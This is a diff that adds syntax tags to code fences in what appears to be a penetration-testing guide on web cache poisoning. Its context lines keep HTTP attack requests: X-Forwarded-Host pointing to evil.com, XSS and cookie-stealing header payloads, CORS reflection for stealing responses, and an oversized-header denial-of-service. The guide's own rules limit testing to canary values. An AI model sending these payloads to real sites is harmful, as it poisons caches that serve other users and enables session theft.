@@ -47,7 +47,7 @@ Cache Providers:
 The cache key is what the cache uses to identify "same resource". Only
 unkeyed components can be poisoned.
 
-```
+```text
 Step 1: Baseline request
   GET /?cb=1234 HTTP/1.1
   Host: target.com
@@ -68,7 +68,7 @@ If response still contains "evil.com" → X-Forwarded-Host is UNKEYED → can be
 
 ### X-Forwarded-Host (Highest Impact)
 
-```
+```http
 GET / HTTP/1.1
 Host: target.com
 X-Forwarded-Host: evil.com
@@ -82,7 +82,7 @@ Next user requesting GET / gets scripts and links pointing to evil.com.
 
 ### X-Forwarded-Scheme
 
-```
+```http
 GET / HTTP/1.1
 Host: target.com
 X-Forwarded-Scheme: http
@@ -94,7 +94,7 @@ Response (cached!):
 
 ### X-Forwarded-For / X-Real-IP (Reflected IP)
 
-```
+```http
 GET /?cb={rand} HTTP/1.1
 Host: target.com
 X-Forwarded-For: <img src=x onerror=alert(1)>
@@ -105,7 +105,7 @@ Response (cached!):
 
 ### Origin / Referer Reflection
 
-```
+```http
 GET /api/jsonp?callback=steal HTTP/1.1
 Host: target.com
 Origin: https://evil.com
@@ -119,7 +119,7 @@ Cached CORS headers allow evil.com to steal authenticated responses.
 
 ### User-Agent (Mobile/Desktop Switching)
 
-```
+```http
 GET / HTTP/1.1
 Host: target.com
 User-Agent: Mozilla/5.0 (Mobile)
@@ -130,7 +130,7 @@ Response (cached!): Mobile version
 
 ### Fat GET (Parameter in Body)
 
-```
+```http
 GET /?cb=1234 HTTP/1.1
 Host: target.com
 Content-Length: 20
@@ -144,7 +144,7 @@ Some caches include the body in cache key. Some don't. Test both.
 
 ### ; Parameter Separator (Rails/Spring)
 
-```
+```http
 GET /home;admin=true?cb={rand} HTTP/1.1
 Host: target.com
 ```
@@ -154,7 +154,7 @@ App sees: `/home;admin=true` → returns admin page
 
 ### URL Encoding Confusion
 
-```
+```http
 GET /home%3Fadmin=true?cb={rand} HTTP/1.1
 Host: target.com
 ```
@@ -164,7 +164,7 @@ App sees: `/home%3Fadmin=true` (raw → different route)
 
 ## 4. XSS via Cache Poisoning
 
-```
+```http
 GET /static/js/i18n/en.js HTTP/1.1
 Host: target.com
 X-Forwarded-Host: evil.com"></script><script>alert(document.cookie)</script><!--
@@ -177,7 +177,7 @@ Now EVERY user loading /static/js/i18n/en.js executes the XSS.
 
 ## 5. CP-DoS (Cache Poisoning Denial of Service)
 
-```
+```http
 GET /static/style.css HTTP/1.1
 Host: target.com
 X-Forwarded-Host: aaaaaaaaa...(10KB of 'a' repeated)
@@ -222,7 +222,7 @@ for header in headers_to_test:
 
 ### Step 3: Impact Verification
 
-```
+```text
 Testing: X-Forwarded-Host
   Cache Key: GET /static/js/main.js?cb={rand}
   Poison Payload: X-Forwarded-Host: attacker-server.com
@@ -231,7 +231,7 @@ Testing: X-Forwarded-Host
 
 ## 7. Output
 
-```
+```text
 findings/
 └── cache_poisoning/
     ├── _cache_fingerprint.json    # Cache provider + key detection
@@ -244,7 +244,7 @@ findings/
 
 ## 8. Rules
 
-```
+```text
 ⛔ Only poison caches with your OWN canary values
 ⛔ Clean up immediately after PoC (send uncached request to flush)
 ⛔ NEVER target production with XSS/cookie-stealing payloads
